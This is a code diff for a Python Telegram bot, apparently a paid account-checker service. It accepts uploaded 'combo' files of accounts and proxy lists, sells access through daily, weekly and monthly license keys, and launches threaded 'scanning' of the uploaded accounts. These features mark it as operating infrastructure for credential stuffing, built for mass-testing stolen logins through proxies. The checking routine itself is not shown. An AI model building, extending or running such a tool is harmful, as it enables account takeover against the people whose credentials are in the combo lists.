+    if str(chat_id) == str(ADMIN_ID): text += f"║     👑 ADMIN PANEL 👑                        ║\n"
+    text += f"╚══════════════════════════════════════════════╝\n\n📋 Plan: {plan}\n⏳ Remaining: {kalan}\n⚡ Thread: {thread}\n"
+    send_message(chat_id, text, keyboard)
+
+def proxy_menu(chat_id):
+    count = len(user_proxies.get(str(chat_id), []))
+    keyboard = {"inline_keyboard": [[{"text": "📥 Proxy Ekle", "callback_data": "proxy_ekle"}, {"text": "🗑️ Proxy Sil", "callback_data": "proxy_sil"}], [{"text": "🔙 Geri", "callback_data": "main_menu"}]]}
+    send_message(chat_id, f"📡 PROXY MENU\n\nLoaded: {count} proxies", keyboard)
+
+def durum_menu(chat_id):
+    if str(chat_id) == str(ADMIN_ID):
+        send_message(chat_id, f"👑 ADMIN STATUS\n\n⚡ Thread: {ADMIN_THREAD}\n\nKeys: {len(keys_db)}\nUsers: {len(users_db)}")
+    else:
+        plan_info = get_plan_info(get_user_plan(chat_id))
+        send_message(chat_id, f"📊 STATUS PANEL\n\n📋 Plan: {plan_info['name']}\n📊 Daily: {users_db.get(str(chat_id), {}).get('daily_used', 0)}/{plan_info['daily_limit'] if plan_info['daily_limit']>0 else '∞'}\n⚡ Thread: {plan_info['thread']}")
+
+def key_menu(chat_id):
+    keyboard = {"inline_keyboard": [[{"text": "📅 Daily Key", "callback_data": "key_daily"}], [{"text": "📆 Weekly Key", "callback_data": "key_weekly"}], [{"text": "🗓️ Monthly Key", "callback_data": "key_monthly"}], [{"text": "🔙 Geri", "callback_data": "main_menu"}]]}
+    send_message(chat_id, "🔑 CREATE KEY", keyboard)
+
+def thread_menu(chat_id):
+    keyboard = {"inline_keyboard": [[{"text": "5", "callback_data": "thread_5"}, {"text": "10", "callback_data": "thread_10"}, {"text": "20", "callback_data": "thread_20"}], [{"text": "🔙 Geri", "callback_data": "main_menu"}]]}
+    send_message(chat_id, f"⚡ THREAD SETTINGS\n\nCurrent: {ADMIN_THREAD}", keyboard)
+
+# ============================================================
+# TELEGRAM DÖNGÜSÜ
+# ============================================================
+def telegram_bot():
+    global offset, ADMIN_THREAD, bakim_modu
+    load_db()
+    offset = 0
+    print("Bot started!")
+    while True:
+        try:
+            r = requests.get(f"https://api.telegram.org/bot{BOT_TOKEN}/getUpdates", params={"offset": offset, "timeout": 30}, timeout=35)
+            data = r.json()
+            if data.get("ok"):
+                for update in data.get("result", []):
+                    offset = update["update_id"] + 1
+                    if "callback_query" in update:
+                        cb = update["callback_query"]
+                        chat_id, data_cb = cb["message"]["chat"]["id"], cb["data"]
+                        if data_cb == "main_menu": ana_menu(chat_id)
+                        elif data_cb == "durum": durum_menu(chat_id)
+                        elif data_cb == "proxy": proxy_menu(chat_id)
+                        elif data_cb == "proxy_ekle":
+                            proxy_waiting[chat_id] = True
+                            send_message(chat_id, "📥 Send your proxy file.")
+                        elif data_cb == "proxy_sil":
+                            user_proxies.pop(str(chat_id), None)
+                            send_message(chat_id, "✅ Proxies removed.")
+                            proxy_menu(chat_id)
+                        elif data_cb == "baslat": send_message(chat_id, "📂 Send your combo file.")
+                        elif data_cb == "multi_start":
+                            send_message(chat_id, "📂 Send files. Type /bitti when done.")
+                            multi_bekleyen[chat_id] = []
+                        elif data_cb == "key_giris": send_message(chat_id, "🔑 /key LICENSE_KEY")
+                        elif data_cb == "key_olustur" and str(chat_id) == str(ADMIN_ID): key_menu(chat_id)
+                        elif data_cb == "key_daily" and str(chat_id) == str(ADMIN_ID): send_message(chat_id, f"✅ Key: {generate_key('daily')}")
+                        elif data_cb == "key_weekly" and str(chat_id) == str(ADMIN_ID): send_message(chat_id, f"✅ Key: {generate_key('weekly')}")
+                        elif data_cb == "key_monthly" and str(chat_id) == str(ADMIN_ID): send_message(chat_id, f"✅ Key: {generate_key('monthly')}")
+                        elif data_cb == "thread_menu" and str(chat_id) == str(ADMIN_ID): thread_menu(chat_id)
+                        elif data_cb.startswith("thread_") and str(chat_id) == str(ADMIN_ID):
+                            ADMIN_THREAD = int(data_cb.split("_")[1])
+                            send_message(chat_id, f"✅ Thread: {ADMIN_THREAD}")
+                            ana_menu(chat_id)
+                        continue
+                    if "message" not in update: continue
+                    msg = update["message"]
+                    chat_id = msg["chat"]["id"]
+                    text = msg.get("text", "")
+                    
+                    if "document" in msg:
+                        file_id = msg["document"]["file_id"]
+                        if chat_id in proxy_waiting:
+                            content = download_file(file_id)
+                            if content:
+                                count = load_user_proxies(chat_id, content)
+                                send_message(chat_id, f"✅ {count} proxies loaded!")
+                            else: send_message(chat_id, "❌ Download failed.")
+                            del proxy_waiting[chat_id]
+                            continue
+                        if chat_id in multi_bekleyen:
+                            multi_bekleyen[chat_id].append(file_id)
+                            send_message(chat_id, f"📂 Added. Total: {len(multi_bekleyen[chat_id])}. /bitti")
+                        else:
+                            send_message(chat_id, "📂 Downloading...")
+                            content = download_file(file_id)
+                            if content:
+                                with open("uploaded_combo.txt", "w", encoding="utf-8") as f: f.write(content)
+                                accounts = cokludosyayukle(["uploaded_combo.txt"])
+                                if accounts:
+                                    send_message(chat_id, f"🔱 {len(accounts)} accounts. Scanning...")
+                                    user_id = str(chat_id)
+                                    if user_id in users_db:
+                                        users_db[user_id]["daily_used"] = users_db[user_id].get("daily_used", 0) + len(accounts)
+                                        save_db()
+                                    threading.Thread(target=tarama_yap, args=(chat_id, accounts, "combo"), daemon=True).start()
+                                else: send_message(chat_id, "❌ No accounts found.")
+                    elif text == "/start": ana_menu(chat_id)
+                    elif text == "/stop":
+                        tarama_durdur[chat_id] = True
+                        send_message(chat_id, "⏹️ Stopping...")
+                    elif text == "/durum": durum_menu(chat_id)
+                    elif text == "/key " or text.startswith("/key "):
+                        key = text.split(" ", 1)[1].strip() if " " in text else ""
+                        if key in keys_db:
+                            kd = keys_db[key]
+                            keys_db[key]["bound_to"] = str(chat_id)
+                            if not kd.get("expires"):
+                                dur = PLANS[kd["type"]]["duration"]
+                                if dur: keys_db[key]["expires"] = (datetime.now() + timedelta(hours=dur)).isoformat()
+                            uid = str(chat_id)
+                            if uid not in users_db: users_db[uid] = {}
+                            users_db[uid]["plan"] = kd["type"]
+                            users_db[uid]["key_expires"] = keys_db[key]["expires"]
+                            users_db[uid]["daily_used"] = 0
+                            save_db()
+                            send_message(chat_id, f"✅ KEY ACTIVATED\n📋 Plan: {get_plan_info(kd['type'])['name']}")
+                        else: send_message(chat_id, "❌ Invalid key.")
+                    elif text == "/bitti":
+                        if chat_id in multi_bekleyen and multi_bekleyen[chat_id]:
+                            send_message(chat_id, "📂 Merging...")
+                            tum = []
+                            for fid in multi_bekleyen[chat_id]:
+                                content = download_file(fid)
+                                if content:
+                                    with open(f"multi_{fid}.txt", "w", encoding="utf-8") as f: f.write(content)
+                                    tum.extend(cokludosyayukle([f"multi_{fid}.txt"]))
+                            benzersiz = list(dict.fromkeys(tum))
+                            if benzersiz:
+                                send_message(chat_id, f"🔱 {len(benzersiz)} accounts. Scanning...")
+                                user_id = str(chat_id)
+                                if user_id in users_db:
+                                    users_db[user_id]["daily_used"] = users_db[user_id].get("daily_used", 0) + len(benzersiz)
+                                    save_db()
+                                threading.Thread(target=tarama_yap, args=(chat_id, benzersiz, "multi"), daemon=True).start()
+                            else: send_message(chat_id, "❌ No valid accounts.")
+                            del multi_bekleyen[chat_id]
+                        else: send_message(chat_id, "❌ Start Multi Scan first.")
+        except Exception as e:
+            print(f"[LOOP] {e}", flush=True)
+            time.sleep(5)
 
 if __name__ == "__main__":
-    print("Bot başlatıldı...")
-    bot.infinity_polling()
+    telegram_bot()
